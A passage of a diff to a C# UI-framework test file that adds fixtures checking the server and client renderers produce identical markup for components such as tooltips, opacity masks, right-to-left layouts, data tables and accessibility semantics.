@@ -5,6 +5,7 @@ using System.Text.Json;
 using eQuantic.UI.Components;
 using eQuantic.UI.Web;
 using eQuantic.UI.Primitives;
+using eQuantic.UI.Tests;
 using FluentAssertions;
 
 namespace eQuantic.UI.Web.Tests;
@@ -47,6 +48,8 @@ public class ComponentParityFixtureTests
         ("progress-determinate", new ProgressBar(0.42f), NoPresses),
         ("progress-indeterminate", new ProgressBar(), NoPresses),
         ("avatar", new Avatar("EM", SizeVariant.Large, "Edgar"), NoPresses),
+        // Empty initials fall back to the person glyph on both sides (#1613).
+        ("avatar-empty-initials", new Avatar("", SizeVariant.Large), NoPresses),
         ("column-of-text", Stack(Space.S3, new Text("one", TypeRole.BodyM, Theme.TextPrimary),
                                            new Text("two", TypeRole.Label, Theme.TextPrimary)), NoPresses),
         ("button-in-column", Stack(Space.S2, new Button("A"), new Button("B", Variant.Outline)), NoPresses),
@@ -76,6 +79,14 @@ public class ComponentParityFixtureTests
         ("box-hover-lift", HoverLift(), NoPresses),
         ("box-hover-lift-simulated",
             new Simulated(SimulatedState.Hovered | SimulatedState.Focused, HoverLift()), NoPresses),
+        // A box's PATTERNS (#1937): a grid, a three-shape drawing tile (solid, inherited at 55%, a
+        // two-stop run) and an image tile, under a gradient and a glow, with every member each kind
+        // has set away from its default. The seven background lists and the data URL are written by
+        // both producers, and their class hashes are what hydration recognises the server's markup by.
+        ("box-patterns", BoxPatterns(), NoPresses),
+        // A tile whose image differs by mode and by contrast, and an image tile with a dark source:
+        // the variants are custom properties of the element, inline on both sides.
+        ("box-pattern-themed", BoxPatternThemed(), NoPresses),
         // A CONTROL in every state (#508): its box's hover, and its focus and press in the families
         // that select under the control, with the ring's slot leading every shadow list. Simulated,
         // the press and the focus land on the base and the control is marked eq-focused.
@@ -85,6 +96,10 @@ public class ComponentParityFixtureTests
         // A picture of a DISABLED control: both producers mask the control's states for its subtree.
         ("control-states-disabled-simulated",
             new Simulated(SimulatedState.Pressed | SimulatedState.Focused, DisabledControlStates()), NoPresses),
+        // A picture of a control holding another (#616): both producers picture the OUTER one, and the
+        // inner control's boxes keep their real focus and press rules, as a real press stops there.
+        ("nested-control-simulated",
+            new Simulated(SimulatedState.Pressed | SimulatedState.Focused, NestedControlStates()), NoPresses),
         // A draggable resting OPEN over a box with its own transform, a colour fade and a hover that
         // lifts it (#511): the offset rides `translate` on both producers, beside the box's
         // `transform`, and its glide joins the box's transition list instead of replacing it.
@@ -95,10 +110,74 @@ public class ComponentParityFixtureTests
             Transition = new TransitionSpec(StyleChannels.Colors),
             Hover = new StyleDiff { Transform = Transform2D.Translate(0, -2) },
         }), _ => { }) { Axis = DragAxis.Horizontal, Min = -80, Max = 0, RestOffset = -80 }, NoPresses),
+        // What only the SDK draws or hears follows the direction (#1569), each under a right to left page and
+        // each written the same on both producers: a glyph that matches the direction turns through the
+        // sign the nearest [dir] sets, and one that does not is drawn as before; a horizontal rest is
+        // written toward the END through the same sign, in pixels and normalized, and a vertical one is not.
+        ("icon-matching-glyph-rtl", new Directionality(TextDirection.RightToLeft, new Icon(Icons.ChevronLeft)), NoPresses),
+        ("icon-pack-glyph-rtl", new Directionality(TextDirection.RightToLeft,
+            new Icon(new IconGlyph("arrowLeft", "M19 12H5m7-7-7 7 7 7", IconGlyphStyle.Stroke))), NoPresses),
+        ("draggable-rest-px-rtl", new Directionality(TextDirection.RightToLeft,
+            new Draggable(new Box(new BoxStyle { Width = 40, Height = 40, Background = Theme.Surface }), _ => { })
+            { Axis = DragAxis.Horizontal, Min = -96, Max = 0, RestOffset = -96 }), NoPresses),
+        ("draggable-rest-normalized-rtl", new Directionality(TextDirection.RightToLeft,
+            new Draggable(new Box(new BoxStyle { Width = 40, Height = 40, Background = Theme.Surface }), _ => { })
+            { Axis = DragAxis.Horizontal, Min = 0, Max = 1, RestOffset = 0.25f, Normalized = true }), NoPresses),
+        ("draggable-rest-vertical-rtl", new Directionality(TextDirection.RightToLeft,
+            new Draggable(new Box(new BoxStyle { Width = 40, Height = 40, Background = Theme.Surface }), _ => { })
+            { Axis = DragAxis.Vertical, Min = 0, Max = 100, RestOffset = 40 }), NoPresses),
         // A drop area over a box that fills across: the same transparent div on both producers, the
         // fill passed through, and the four drag events declared by the server and attached by the client.
         ("drop-target", new DropTarget(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), _ => { }), NoPresses),
         ("drop-target-disabled", new DropTarget(new Box(new BoxStyle { Height = 40 }), _ => { }) { Enabled = false }, NoPresses),
+        // What a person can ask the menu of (#1531): the same transparent div, marked, with the request's event
+        // declared by the server and attached by the client; and a panel opened at a point of its anchor.
+        ("context-target", new ContextTarget(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), _ => { }), NoPresses),
+        ("context-target-disabled", new ContextTarget(new Box(new BoxStyle { Height = 40 }), _ => { }) { Enabled = false }, NoPresses),
+        // What hears the raw pointer (#1562): the same transparent div, marked with its behaviour, with the pointer's
+        // event declared by the server and attached by the client.
+        ("listener", new Listener(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        ("listener-opaque", new Listener(new Box(new BoxStyle { Height = 40 })) { Behavior = HitTestBehavior.Opaque }, NoPresses),
+        ("listener-translucent", new Listener(new Box(new BoxStyle { Height = 40 })) { Behavior = HitTestBehavior.Translucent }, NoPresses),
+        // A listener that holds the pointer for a drag carries the mark the pointer controller reads (#1664).
+        ("listener-holds", new Listener(new Box(new BoxStyle { Height = 40 })) { HoldsPointer = true }, NoPresses),
+        // Gestures of the app's own (#1563): the same transparent div, its child's box being its box, on both producers.
+        ("raw-gesture-detector", new RawGestureDetector(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), []), NoPresses),
+        // The focus of a subtree (#1897): a transparent div marked for the focus manager's driver, with the event it is
+        // asked for its node through, declared by the server and attached by the client. Around a box that holds no
+        // control the host is a stop of its own; around a control it is none.
+        ("focus", new Focus(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        ("focus-around-a-control", new Focus(new Pressable(new Box(new BoxStyle { Width = 40, Height = 40 }), () => { })), NoPresses),
+        ("focus-scope", new FocusScope(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        // A node that may not take the focus around no control is no stop: a press would focus a host with a tabindex.
+        ("focus-that-may-not-take-the-focus",
+            new Focus(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), canRequestFocus: false), NoPresses),
+        // A subtree faded along a gradient (#1938): the one wrapper with its mask-image, for each kind and each
+        // size of an ellipse, a single stop (written twice), stops CSS moves up (written resolved), a hard step,
+        // and a Fill child whose 100% and cap the wrapper carries. The strings are written by the server's OpacityGradientCss
+        // and the twin's opacityGradientCss, and the atomic class names pin them to each other.
+        ("opacity-mask-linear", new OpacityMask(new LinearOpacityGradient(135, [new(0, 1), new(1, 0)]),
+            new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        ("opacity-mask-radial-hero", new OpacityMask(
+            new RadialOpacityGradient(new(0.7f, 0.35f), RadialExtent.Fraction(0.7f, 0.7f), [new(0.35f, 1), new(0.76f, 0)]),
+            new Box(new BoxStyle { Width = SizeValue.Fill, MaxWidth = 320, Height = SizeValue.Fill })), NoPresses),
+        ("opacity-mask-closest-side", new OpacityMask(new RadialOpacityGradient(new(0.5f, 0.5f), RadialExtent.ClosestSide, [new(0, 1), new(1, 0)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-farthest-side", new OpacityMask(new RadialOpacityGradient(new(0.2f, 0.9f), RadialExtent.FarthestSide, [new(0, 1), new(1, 0)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-closest-corner", new OpacityMask(new RadialOpacityGradient(new(0.25f, 0.5f), RadialExtent.ClosestCorner, [new(0, 1), new(1, 0)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-farthest-corner", new OpacityMask(new RadialOpacityGradient(new(0.5f, 0.5f), default, [new(0.055f, 1), new(0.325f, 0.2f)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-dp-single-stop", new OpacityMask(new RadialOpacityGradient(new(0.5f, 0.5f), RadialExtent.Dp(120, 80.5f), [new(0.3f, 0.5f)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-resolved-stops", new OpacityMask(new LinearOpacityGradient(90, [new(0.6f, 1), new(0.3f, 0)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("opacity-mask-hard-step", new OpacityMask(new LinearOpacityGradient(200.5f, [new(0, 1), new(0.5f, 0.75f), new(0.5f, 0.25f), new(1, 0)]),
+            new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
+        ("anchored-at", new Anchored(new Box(new BoxStyle { Width = 200, Height = 40 }), new Box(new BoxStyle { Width = 120, Height = 80 }),
+            at: new Point(120, 30),
+            open: true), NoPresses),
         // A pinned header's scrolled diff with every member (#506), through the builder a box's
         // states use, over the header's base, whose border is its bottom edge.
         ("pinned-scrolled", new Pinned(new Box(new BoxStyle { Height = 40 }))
@@ -111,6 +190,29 @@ public class ComponentParityFixtureTests
             },
             Transition = new TransitionSpec(StyleChannels.Colors),
         }, NoPresses),
+        // The boxes inside a header follow its scroll (#1769), on a header with no scrolled style of
+        // its own: the header-scrolled family, beside a hover on the same fill.
+        ("header-scrolled-boxes", new Pinned(Stack(0,
+            new Box(new BoxStyle
+            {
+                Width = 96, Height = 96,
+                Transition = new TransitionSpec(StyleChannels.Opacity | StyleChannels.Transform),
+                Scrolled = new StyleDiff { Opacity = 0, Transform = Transform2D.Scale(0.6f) },
+            }),
+            new Box(new BoxStyle
+            {
+                Width = 80, Height = 32, Background = Theme.SurfaceSubtle,
+                Scrolled = new StyleDiff { Background = Theme.Surface },
+                Hover = new StyleDiff { Background = Theme.SurfaceHighlight },
+            }))), NoPresses),
+        // A header that COLLAPSES (#1558): it pins above its offset by what it gives up, and carries the extent for the
+        // runtime to publish the fraction by.
+        ("pinned-collapsing", new Pinned(new Box(new BoxStyle { Height = 200 }), 56) { CollapseExtent = 144 }, NoPresses),
+        // The boxes inside a header that COLLAPSES blend into their collapsed look (#1558): every member the diff can
+        // name, interpolated on the header's fraction from the box's resting value, beside a hover on the same fill.
+        // Simulated, a member the shown state sets is the state's, and the collapse leaves it be.
+        ("header-collapsed-boxes", CollapsedBoxes(simulated: false), NoPresses),
+        ("header-collapsed-boxes-simulated", CollapsedBoxes(simulated: true), NoPresses),
         // The same builder writes a hover border along the edges the box draws, and a width alone
         // in the base's colour, as Photon draws them (#506).
         ("box-hover-border-edge", new Box(new BoxStyle
@@ -124,8 +226,16 @@ public class ComponentParityFixtureTests
         ("pressable-through-wrappers", Stack(Space.S2,
             new Pressable(new InView(LiftCard(), _ => { }), () => { }),
             new Pressable(new AdaptiveNode(LiftCard(), medium: LiftCard()), () => { }),
-            new Pressable(new Image("/light.png", 40, 40, label: "logo") { DarkSource = "/dark.png" }, () => { })),
+            new Pressable(new Image("/light.png", 40, 40, label: "logo", darkSource: "/dark.png"), () => { })),
             NoPresses),
+        // A value that moves (#1559): the child built for the value the node appears at, in a wrapper that
+        // draws no box, and a control around it reads the fill and the cap of what it built.
+        ("animated-builder", new AnimatedBuilder(1,
+            value => new Text(value == 0 ? "at start" : "after", TypeRole.BodyM, Theme.TextPrimary), from: 0), NoPresses),
+        ("pressable-through-animated-builder",
+            new Pressable(new AnimatedBuilder(1, _ => LiftCard(), from: 0), () => { }), NoPresses),
+        ("pressable-around-capped-animated-builder", new Pressable(new AnimatedBuilder(1,
+            _ => new Box(new BoxStyle { Width = SizeValue.Fill, MaxWidth = 640, Height = 40 }), from: 0), () => { }), NoPresses),
         // A state that leaves nothing to draw writes the ring's slot alone: a hover that sets the
         // elevation to 0 over a box whose only shadow was its elevation.
         ("box-hover-drops-shadow", new Box(new BoxStyle
@@ -133,6 +243,32 @@ public class ComponentParityFixtureTests
             Width = 40, Height = 40, Elevation = 2,
             Hover = new StyleDiff { Elevation = 0 },
         }), NoPresses),
+        // A subtree that reads RIGHT TO LEFT (#1568): its host draws no box and says dir, a padding larger at
+        // its start and a border at its start alone are written as logical CSS, a symmetric one keeps the
+        // physical shorthand, and a child positioned at its start is measured from the inline start.
+        ("directionality-rtl", new Directionality(TextDirection.RightToLeft, StartAndEnd()), NoPresses),
+        ("directionality-ltr", new Directionality(TextDirection.LeftToRight, StartAndEnd()), NoPresses),
+        // A section that names its own faces (#2300): its theme writes a face scope on its child's own element, the
+        // marker class and the two face variables as atomic classes, and nothing where its faces are the ones in
+        // effect. Of two sections on one element the inner one is written, and a mono text keeps its own face.
+        ("theme-faces-differ", new Primitives.Theme(SubtreeFacesTheme.Section(Theme), FacedLines()), NoPresses),
+        ("theme-faces-equal", new Primitives.Theme(new SubtreeFacesTheme(Theme, text: null, mono: null), FacedLines()), NoPresses),
+        ("theme-faces-nested", new Primitives.Theme(SubtreeFacesTheme.Section(Theme),
+            new Primitives.Theme(new SubtreeFacesTheme(Theme, new FontFamily("Newsreader"), SubtreeFacesTheme.VictorMono),
+                new Text("Pricing", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        ("theme-faces-mono-child", new Primitives.Theme(SubtreeFacesTheme.Section(Theme),
+            new Text("let x = 1;", TypeRole.BodyM, Theme.TextPrimary, mono: true)), NoPresses),
+        // Sections on different elements (#2300): one going back to the app's faces inside a branded one writes its
+        // scope back to them, and after it the branded faces are in effect again, so a section naming them writes nothing.
+        ("theme-faces-nested-apart", new Primitives.Theme(SubtreeFacesTheme.Section(Theme), Stack(Space.S2,
+            new Primitives.Theme(new SubtreeFacesTheme(Theme, text: null, mono: null),
+                Stack(Space.S2, new Text("inside", TypeRole.BodyM, Theme.TextPrimary))),
+            new Text("after", TypeRole.BodyM, Theme.TextPrimary),
+            new Primitives.Theme(SubtreeFacesTheme.Section(Theme), new Text("again", TypeRole.BodyM, Theme.TextPrimary)))),
+            NoPresses),
+        // A child centred by a start at half the stack and a shift of half itself back: the shift moves
+        // toward the end through the token sheet's --eq-inline, so it stays centred in both directions.
+        ("shifted-centre", ShiftedCentre(), NoPresses),
 
         // A BROAD sweep of the library. Every one of these has a twin whose constructor mirrors
         // the C# one parameter for parameter, so the same arguments build the same component on
@@ -156,16 +292,68 @@ public class ComponentParityFixtureTests
         ("pagination", new Pagination(5, 2), NoPresses),
         ("page-indicator", new PageIndicator(4, 1), NoPresses),
         ("tooltip", new Tooltip(new Text("hover", TypeRole.BodyM, Theme.TextPrimary), "the tip"), NoPresses),
+        // A pressable around one button is that button (#2319), and both producers put on it what is said of the
+        // pressable: a tooltip's description, the wrapper being no stop; never a label with no words over the button's
+        // own; and nothing for a link, which a pressable does not lend itself to.
+        ("tooltip-around-a-lent-pressable", new Tooltip(
+            new Pressable(new IconButton(new Icon(Icons.Info), "Help"), () => { }), "Opens the help"), NoPresses),
+        ("pressable-with-an-empty-label-around-a-button",
+            new Pressable(new IconButton(new Icon(Icons.Info), "Help"), () => { }) { Label = "" }, NoPresses),
+        ("pressable-around-a-link", new Pressable(
+            new Link("/help", new Icon(Icons.Info)), () => { }) { Label = "Help" }, NoPresses),
+        ("pressable-around-a-pressable-around-a-link", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }), () => { }) { Label = "Open" }, NoPresses),
+        ("pressable-around-a-yielded-checkbox", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }) { Role = PressableRole.Checkbox },
+            () => { }) { Label = "Open" }, NoPresses),
+        ("pressable-around-a-disabled-yielded-pressable", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }) { Disabled = true },
+            () => { }) { Label = "Open" }, NoPresses),
+        // A message the markup escapes (#1613): the server hashes the words as they are, never as escaped, so its id is the browser's.
+        ("tooltip-escaped-message", new Tooltip(new Text("save", TypeRole.BodyM, Theme.TextPrimary), "Save & close <now>"), NoPresses),
+        // Two tooltips whose messages are components (#1613): the id hashes the words of the LOWERED panel, which a
+        // component says only once built, so the server's ids are the ones the client writes and neither shares one.
+        ("tooltips-component-messages", Stack(Space.S2,
+            new Tooltip(new Text("one", TypeRole.BodyM, Theme.TextPrimary), new Button("Save")),
+            new Tooltip(new Text("two", TypeRole.BodyM, Theme.TextPrimary), new Button("Discard"))), NoPresses),
+        // A panel with no words is named by its place in the tree, the same step on both sides.
+        ("tooltip-empty-message", Stack(Space.S2,
+            new Tooltip(new Text("one", TypeRole.BodyM, Theme.TextPrimary), new Box(new BoxStyle { Width = 8 })),
+            new Tooltip(new Text("two", TypeRole.BodyM, Theme.TextPrimary), new Box(new BoxStyle { Width = 8 }))), NoPresses),
         ("tabs", new Tabs(["One", "Two", "Three"], 1), NoPresses),
         ("search-field", new SearchField("term"), NoPresses),
         ("text-input", new TextInput("value", null, "Label"), NoPresses),
+        // A kind and the affixes beside the entry (#1761), and the two fields built on them (#1764). Each with a
+        // helper, so the line under it is not the empty one `text-input` is a known divergence for.
+        ("text-input-kind", new TextInput("a@b", null, "E-mail", helper: "Where the receipt goes",
+            kind: TextEntryKind.Email, prefix: "to", suffix: "@work"), NoPresses),
+        // A field that takes text: its input is declared on the server, so the twin must wire it (#1985).
+        ("text-input-typed", new TextInput("value", _ => { }, "Label", helper: "Typed into"), NoPresses),
+        ("money-input", new MoneyInput(123450, null, "Price", Currency.Euro, helper: "VAT included"), NoPresses),
+        ("number-input", new NumberInput(3, null, "Lead time", "days", 1, 30, helper: "Working days"), NoPresses),
         ("radio-group", new RadioGroup(["a", "b"], 0), NoPresses),
+        // A group named by its title (#1607): the title is a part beside the group, which both producers take as a
+        // nameable control, so the group's aria-labelledby names the part's id.
+        ("radio-group-named-by-its-title", new RadioGroup(["a", "b"], 0, _ => { }, "Plan"), NoPresses),
+        // A titled checkbox is named by its title's part inside it, so a heading beside two of them names the group
+        // around them; and a disabled radio group is no group, so its heading is no part and leaves the group's name
+        // alone (#1607).
+        ("titled-checkboxes-beside-a-heading", new Group(Stack(8,
+            new LabelPart(new Text("Notifications", TypeRole.Label, Theme.TextPrimary)),
+            new Checkbox(false, () => { }, "Email"), new Checkbox(true, () => { }, "SMS"))), NoPresses),
+        ("disabled-radio-group-beside-a-heading", new Group(Stack(8,
+            new LabelPart(new Text("Delivery", TypeRole.Label, Theme.TextPrimary)),
+            new RadioGroup(["a", "b"], 0, _ => { }, "Shipping") { Disabled = true })), NoPresses),
         ("empty-state", new EmptyState(new Icon(Icons.Search), "Nothing here", "Try another term"), NoPresses),
+        // A glyph that fills by the even-odd rule says so on its path, on both sides (#1210).
+        ("icon-even-odd", new Icon(new IconGlyph("ring", "M12 2a10 10 0 1 0 0 20a10 10 0 1 0 0-20zM12 7a5 5 0 1 0 0 10a5 5 0 1 0 0-10z", EvenOdd: true)), NoPresses),
 
         // COMPOSITES: the components that build a tree rather than a control. They have the most
         // structure, so the most surface on which two lowerings can quietly disagree — and every
         // one of them takes an ITEM type whose twin has to line up as well.
         ("menu-closed", new Menu(new Button("Open"), [new MenuItem("One"), new MenuItem("Two")]), NoPresses),
+        ("context-menu-closed", new ContextMenu(new Text("row", TypeRole.BodyM, Theme.TextPrimary),
+            [new MenuItem("Rename"), new MenuItem("Delete") { Destructive = true }]), NoPresses),
         ("dialog", new Dialog("Delete this?", "It cannot be undone.",
             [new DialogAction("Cancel", null, Variant.Ghost), new DialogAction("Delete")]), NoPresses),
         ("list-item", new ListItem("Title", "and a subtitle"), NoPresses),
@@ -176,6 +364,41 @@ public class ComponentParityFixtureTests
             [new DataColumn("Name", GridTrack.Flex()), new DataColumn("Size", GridTrack.Fixed(80), TextAlignment.End)],
             [new DataRow("a", [new Text("alpha", TypeRole.BodyM, Theme.TextPrimary),
                                new Text("1", TypeRole.BodyM, Theme.TextPrimary)])]), NoPresses),
+        // A list and tables with a style of their own and builders (#1614): the list lays its style over its rows
+        // through a theme for the subtree and a row's own wins, the builders draw the headings and the cells, and a
+        // builder's heading with no colour takes the heading's, the sorted one for the sorted column.
+        ("list-with-a-style", new List([new ListItem("Inbox"), new ListItem("Sent", style: new ListTheme { ItemHeight = 71 })],
+            style: new ListTheme { ItemHeight = 61 }), NoPresses),
+        ("table-with-builders", new Table(["Name", "Size"], [["a", "1"]],
+            headerBuilder: i => new Text(i == 0 ? "Who" : "How much", TypeRole.BodyM, Theme.TextPrimary),
+            cellBuilder: (_, column) => column == 1
+                ? new Icon(Icons.Check)
+                : new Text("alpha", TypeRole.BodyM, Theme.TextPrimary),
+            style: new TableTheme { RowMinHeight = 53 }), NoPresses),
+        ("data-table-header-builder", new DataTable(
+            [new DataColumn("Name", GridTrack.Flex(), Sortable: true),
+             new DataColumn("Size", GridTrack.Fixed(80), TextAlignment.End, Sortable: true)],
+            [new DataRow("a", [new Text("alpha", TypeRole.BodyM, Theme.TextPrimary),
+                               new Text("1", TypeRole.BodyM, Theme.TextPrimary)])],
+            headerBuilder: i => new Text(i == 0 ? "Who" : "How much"),
+            style: new TableTheme { DataRowHeight = 59 })
+        {
+            SortColumn = 1,
+            SortDirection = SortDirection.Ascending,
+            OnSort = _ => { },
+        }, NoPresses),
+        // A table whose app keeps its columns' order and widths (#1538): the columns drawn in the app's order and
+        // the cells under them, the header a horizontal sortable of its headings in the SDK's words, and a
+        // separator around a draggable edge at the fixed column's heading, beside its item.
+        ("data-table-columns", new DataTable(
+            [new DataColumn("Name", GridTrack.Flex()), new DataColumn("Size", GridTrack.Fixed(80), TextAlignment.End)],
+            [new DataRow("a", [new Text("alpha", TypeRole.BodyM, Theme.TextPrimary),
+                               new Text("1", TypeRole.BodyM, Theme.TextPrimary)])])
+        {
+            ColumnOrder = [1, 0],
+            OnColumnsReordered = _ => { },
+            OnColumnResized = (_, _) => { },
+        }, NoPresses),
         // A TABLE VIEW at offset zero (#982): the four bands of cells, the four of marks and both
         // scrollbars, each cell placed in its band, and a mark over the corner cut into one piece per
         // band it reaches. The after-pass moves the layers by transform; what both sides write is the
@@ -197,8 +420,19 @@ public class ComponentParityFixtureTests
         // value in a cell, and a range selected, so the band, the ring and the fill handle are marks.
         ("spreadsheet", Sheet(), NoPresses),
         ("spreadsheet-editing", new eQuantic.UI.Spreadsheets.Spreadsheet(Editing()) { Width = SizeValue.Fill, Height = SizeValue.Fixed(240) }, NoPresses),
+        // Two spreadsheets on one page, two tables with no label, two group table views with none, and two
+        // calendars of one month: every spreadsheet is labelled alike, an unlabelled table view hashed the empty
+        // string, a group's reading order owns its cells as a table's does (#1331), and a calendar is labelled by
+        // its month, so their cells shared ids. Each owns its own now (#1115, #1426).
+        ("two-spreadsheets", Stack(8, Sheet(), Sheet()), NoPresses),
+        ("two-unlabelled-tables", Stack(8, Unlabelled(), Unlabelled()), NoPresses),
+        ("two-unlabelled-group-tables", Stack(8, UnlabelledGroup(), UnlabelledGroup()), NoPresses),
+        ("two-calendars", Stack(8, new eQuantic.UI.Components.Calendar(new DateOnly(2026, 7, 17)),
+            new eQuantic.UI.Components.Calendar(new DateOnly(2026, 7, 17))), NoPresses),
         ("formula-bar", new eQuantic.UI.Spreadsheets.FormulaBar(Editing()), NoPresses),
         ("name-box", new eQuantic.UI.Spreadsheets.NameBox(Editing()), NoPresses),
+        // A Go To that named nothing (#1078): the box invalid and described, and the message in the panel's region.
+        ("name-box-invalid", new eQuantic.UI.Spreadsheets.NameBox(NamedNothing()), NoPresses),
         ("status-bar", new eQuantic.UI.Spreadsheets.StatusBar(Summing()), NoPresses),
         ("status-bar-general", new eQuantic.UI.Spreadsheets.StatusBar(Summing("123456789012", "1", "2")), NoPresses),
         ("status-bar-small", new eQuantic.UI.Spreadsheets.StatusBar(Summing("0.0000000001", "-0.0000000003", "text")), NoPresses),
@@ -214,10 +448,115 @@ public class ComponentParityFixtureTests
         // that. Opening a Select and switching an Accordion's open section are the two smallest
         // changes of state that rewrite a subtree.
         ("select-opens", new Select(["alpha", "beta", "gamma"], 0), [0]),
+        // A grouped Select opened (#677): the listbox holds the ungrouped option, then the labelled
+        // group with its heading and its options, numbered across the group on both producers.
+        ("select-grouped-opens", new Select(["Lisboa"], 0, groups: [new OptionGroup("A seguir", ["Braga", "Faro"])]), [0]),
+        // A subtree heard as one stop, or passed over (#1567): the parts a merge hides and the ids its stop is
+        // named by, and the host an exclusion marks, written alike by both producers.
+        ("merge-a-checkbox-and-its-description", new MergeSemantics(Line(false,
+            new Checkbox(true, title: "Agree"), new Text("to the terms", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        ("merge-read-content", new MergeSemantics(Line(false,
+            new Text("Total", TypeRole.BodyM, Theme.TextPrimary),
+            new ExcludeSemantics(new Text("JD", TypeRole.BodyM, Theme.TextPrimary)),
+            new Text("42 EUR", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        // A merge that is a HEADING (#1611): the host is an h{level} while everything inside is phrasing and a div
+        // with role="heading" when it is not, and the two producers decide it alike, from the markup they wrote.
+        ("merge-a-heading-over-a-text", new MergeSemantics(new Text("Inbox", TypeRole.Title, Theme.TextPrimary), 1), NoPresses),
+        ("merge-a-heading-over-a-row", new MergeSemantics(Line(false,
+            new Text("Acme", TypeRole.Title, Theme.TextPrimary), new Text("beta", TypeRole.Caption, Theme.TextPrimary)), 1), NoPresses),
+        ("merge-a-heading-over-an-image", new MergeSemantics(new Image("/logo.png", 96, 24, label: "Acme"), 1), NoPresses),
+        ("merge-a-heading-keeps-a-control", new MergeSemantics(Line(false,
+            new Text("Inbox", TypeRole.Title, Theme.TextPrimary), new Pressable(new Text("Close", TypeRole.BodyM, Theme.TextPrimary), () => { })), 2), NoPresses),
+        // The navigation's content half (#1611): a title that is not a string, and destinations that are nodes.
+        ("app-bar-row-title", new AppBar(Line(false, new Text("Acme"), new Text("beta", TypeRole.Caption)),
+            actions: [new IconButton(new Icon(Icons.Search), "Search"), new Text("Help")]), NoPresses),
+        ("bottom-navigation-node-icons", new BottomNavigation(
+        [
+            new(new Icon(Icons.Person), "Home", new Icon(Icons.Heart)) { BadgeCount = 2 },
+            new(new Icon(new IconGlyph("pack", "M1 1h3v3H1z")), "Pack"),
+            new(new Icon(Icons.Mail, color: Theme.TextPrimary), "Mail"),
+        ], 0), NoPresses),
+        ("exclude-a-subtree", Line(false,
+            new ExcludeSemantics(new Text("Decoration", TypeRole.BodyM, Theme.TextPrimary)),
+            new Text("Shown", TypeRole.BodyM, Theme.TextPrimary)), NoPresses),
+        ("exclude-not-excluding",
+            new ExcludeSemantics(new Text("Read", TypeRole.BodyM, Theme.TextPrimary)) { Excluding = false }, NoPresses),
+        // A dialog named by the part that titles it (#1916): the part's host, its id scoped by its path, and the
+        // layer's aria-labelledby beside its label, written alike by both producers. A part outside every layer
+        // takes no id.
+        ("layer-titled-by-its-part", new Overlay(Stack(8,
+            new LabelPart(new Text("Rename file", TypeRole.Title, Theme.TextPrimary)),
+            new Text("The name is shared.", TypeRole.BodyM, Theme.TextPrimary)),
+            label: "Settings"), NoPresses),
+        ("part-outside-every-layer", new LabelPart(new Text("Orders", TypeRole.BodyM, Theme.TextPrimary)), NoPresses),
+        // A part inside a part is words of the outer one, so the layer lists the outer part alone.
+        ("layer-titled-by-a-part-inside-a-part", new Overlay(new LabelPart(Line(false,
+            new LabelPart(new Text("Rename", TypeRole.Title, Theme.TextPrimary)),
+            new Text("file", TypeRole.Title, Theme.TextPrimary)))), NoPresses),
+        // The other nameables (#1916): a field named by the label beside it and described after its own description, a
+        // group named by its part, and a checkbox named by the part beside it.
+        ("field-named-and-described-by-its-parts", Stack(8,
+            new LabelPart(new Text("Email", TypeRole.Label, Theme.TextPrimary)),
+            new TextEntry("", _ => { }, description: "Required"),
+            new DescriptionPart(new Text("We never share it.", TypeRole.Caption, Theme.TextPrimary))), NoPresses),
+        ("group-named-by-its-part", new Group(Stack(8,
+            new LabelPart(new Text("Shipping", TypeRole.Title, Theme.TextPrimary)),
+            new Text("Two days", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        ("checkbox-named-by-the-part-beside-it", Line(false,
+            new Pressable(new Box(new BoxStyle { Width = 22, Height = 22 }), () => { })
+            {
+                Role = PressableRole.Checkbox,
+                Selected = true,
+            },
+            new LabelPart(new Text("I accept", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        // A part named by its author (#1935): a host with role="img" and its label over a glyph and a dot, written alike
+        // by both producers; with no label, a host with no role; inside a merge, one part the stop is named by, its
+        // hidden glyph notwithstanding.
+        ("part-named-by-its-author", Line(false,
+            new Semantics(Line(false, new Icon(Icons.Mail), new Box(new BoxStyle { Width = 8, Height = 8 }))) { Label = "Inbox" },
+            new Text("Shown", TypeRole.BodyM, Theme.TextPrimary)), NoPresses),
+        ("part-with-no-name", new Semantics(new Text("Draft", TypeRole.BodyM, Theme.TextPrimary)), NoPresses),
+        ("merge-a-named-part", new MergeSemantics(Line(false,
+            new Semantics(Line(false, new Icon(Icons.Warning), new Box(new BoxStyle { Width = 8, Height = 8 }))) { Label = "Warning" },
+            new Text("Disk almost full", TypeRole.BodyM, Theme.TextPrimary))), NoPresses),
+        // A LIST A POINTER SORTS (#1535): no element of its own, its column marked, and the reports the
+        // browser's controller dispatches declared by the server. Its words (#1564) are attributes both sides
+        // write, escaped alike.
+        ("sortable-column", new Sortable(Stack(0, new SortableItem(new Text("a", TypeRole.BodyM, Theme.TextPrimary), "a"),
+            new SortableItem(new Text("b", TypeRole.BodyM, Theme.TextPrimary), "b")), "todo", _ => { },
